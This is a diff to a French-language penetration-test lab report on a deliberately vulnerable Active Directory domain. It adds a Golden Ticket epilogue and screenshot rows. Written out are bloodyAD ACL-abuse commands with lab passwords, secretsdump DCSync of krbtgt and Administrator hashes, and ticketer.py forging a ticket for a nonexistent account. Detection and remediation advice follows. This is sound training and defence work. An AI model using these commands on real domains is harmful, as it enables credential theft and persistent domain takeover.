@@ -257,6 +257,8 @@ Ils existent pour démontrer qu'**il ne suffit pas de corriger une primitive**.
 | **`16-saut3-writedacl-et-membre-deja-present.png`** | `bloodyAD ... -u t.dubois -p 'Pfa-Lab-Dubois-2026!' add genericAll GG_IT_Admins t.dubois` puis `... add groupMember GG_IT_Admins t.dubois` | KALI01 | 18:17 UTC |
 | **`17-saut3-backdoor-dacl-et-ajout-fontaine.png`** | `bloodyAD ... -u t.dubois -p 'Pfa-Lab-Dubois-2026!' add genericAll GG_IT_Admins l.fontaine` puis `... -u l.fontaine -p 'Football1' add groupMember GG_IT_Admins l.fontaine` | KALI01 | 18:19 UTC |
 | **`18-saut4-dcsync-fontaine.png`** | `secretsdump.py -just-dc-user krbtgt pfa.local/l.fontaine:'Football1'@10.10.10.10` | KALI01 | 18:20 UTC |
+| `20-golden-ticket-forge-et-compte-inexistant.png` | `lookupsid.py ... 0`, `ticketer.py -nthash 97abbed... -domain-sid S-1-5-21-2665691676-3121967543-3179278900 -domain pfa.local fantome`, `bloodyAD ... get object fantome`, `nxc smb DC01.pfa.local -k --use-kcache` | KALI01 | 18:22 UTC |
+| **`21-golden-ticket-dcsync-administrator.png`** | `export KRB5CCNAME=fantome.ccache` puis `secretsdump.py -k -no-pass -just-dc-user Administrator DC01.pfa.local` | KALI01 | 18:25 UTC |
 
 > **À partir d'ici, les commandes écrivent dans l'annuaire.** Tout ce qui suit
 > modifie `20-vulnerable` de façon permanente : appartenances de groupe, mots de
@@ -683,3 +685,104 @@ reconstruire l'annuaire et de régénérer l'AMI `20-vulnerable`. **Non tranché
 - activer l'audit des modifications de descripteurs de sécurité (événements
   **5136** et **4670**), sans quoi aucun de ces sauts ne laisse de trace
   exploitable.
+
+
+---
+
+# Épilogue — Golden Ticket : l'identité fabriquée
+
+Tâche 3.9. Menée à 18:22 UTC depuis KALI01, avec le condensat `krbtgt` obtenu
+aux deux chapitres précédents.
+
+## Le principe
+
+Un TGT est signé par la clé du compte `krbtgt`. Cette clé est désormais connue.
+Il devient donc possible d'**en fabriquer un hors ligne** : nom d'utilisateur,
+appartenances de groupe, durée de vie, tout est choisi par l'attaquant. Le
+contrôleur l'acceptera, puisqu'il vérifie la signature avec cette même clé.
+
+Le SID du domaine, seul élément manquant, est lisible par n'importe quel compte
+authentifié :
+
+```
+[*] Domain SID is: S-1-5-21-2665691676-3121967543-3179278900
+```
+
+## La démonstration : un compte qui n'existe pas
+
+Le ticket a été forgé pour `fantome`, **volontairement absent de l'annuaire**.
+
+La sortie de `ticketer.py` est à lire attentivement : *Creating basic skeleton
+ticket*, *Customizing ticket for pfa.local/fantome*, *Signing/Encrypting final
+ticket*, *Saving ticket in fantome.ccache*. **Aucun échange réseau.** C'est de
+la cryptographie locale, rien d'autre. Le contrôleur n'apprend l'existence de
+`fantome` qu'au moment où on lui présente le ticket.
+
+Preuve que le compte n'existe pas (`20-...png`) :
+
+```
+bloodyAD.exceptions.NoResultError: No object found in DC=pfa,DC=local
+with filter: (sAMAccountName=fantome)
+```
+
+Et preuve qu'il est administrateur du domaine (`21-...png`) :
+
+```
+secretsdump.py -k -no-pass -just-dc-user Administrator DC01.pfa.local
+
+[*] Using the DRSUAPI method to get NTDS.DIT secrets
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:cd9ea6b14f7892f285e98d82a431d26b:::
+```
+
+**Les deux captures côte à côte constituent la démonstration la plus forte du
+rapport** : ce compte n'existe nulle part dans l'annuaire, et il vient de
+répliquer le condensat du compte `Administrator`.
+
+## Une erreur en chemin, et ce qu'elle apprend
+
+La première tentative de validation a échoué :
+
+```
+nxc smb DC01.pfa.local -k --use-kcache
+[-] PFA.LOCAL\fantome from ccache STATUS_MORE_PROCESSING_REQUIRED
+```
+
+Deux hypothèses étaient possibles : un défaut de `netexec` sur la combinaison
+`-k --use-kcache`, ou un refus du contrôleur au titre du contrôle
+**PAC_REQUESTOR** introduit par KB5020805 (novembre 2022), qui vérifie que le
+SID demandeur correspond à un compte réel.
+
+Le test avec Impacket a tranché : **le ticket est valide, c'était `netexec`.**
+
+La leçon est méthodologique et mérite d'être défendue devant un jury : un échec
+d'outil n'est pas un échec d'attaque. Conclure à la première erreur aurait
+conduit à déclarer le domaine protégé alors qu'il ne l'est pas. **Il faut
+toujours confirmer avec un second outil parlant le même protocole.**
+
+## Portée
+
+Le Golden Ticket est une **persistance**, pas une élévation : il suppose le
+domaine déjà compromis. Mais il survit à presque tout correctif :
+
+- il ne dépend d'aucun compte existant, donc désactiver des comptes ne change
+  rien ;
+- il ne dépend d'aucun mot de passe utilisateur, donc une rotation générale ne
+  change rien ;
+- il reste valide **tant que la clé de `krbtgt` est inchangée**.
+
+Seule la rotation **deux fois** du mot de passe de `krbtgt` l'invalide : la
+première rotation conserve l'ancienne clé dans l'historique, la seconde
+seulement la purge. C'est pourquoi, après une compromission avérée, la
+reconstruction du domaine reste la seule réponse pleinement sûre.
+
+## Correctifs et détection en phase 4
+
+- rotation double de `krbtgt`, espacée d'au moins la durée de vie maximale d'un
+  ticket (10 h par défaut) pour ne pas interrompre les sessions en cours ;
+- surveillance de l'événement **4769** portant un nom d'utilisateur absent de
+  l'annuaire : c'est la signature la plus directe d'un ticket forgé ;
+- surveillance des demandes de réplication (**4662** sur les GUID
+  `1131f6aa-...` et `1131f6ad-...`) venant d'une adresse qui n'est pas un
+  contrôleur de domaine ;
+- réduction de la durée de vie des tickets, qui ne bloque pas l'attaque mais
+  réduit la fenêtre d'un ticket volé.
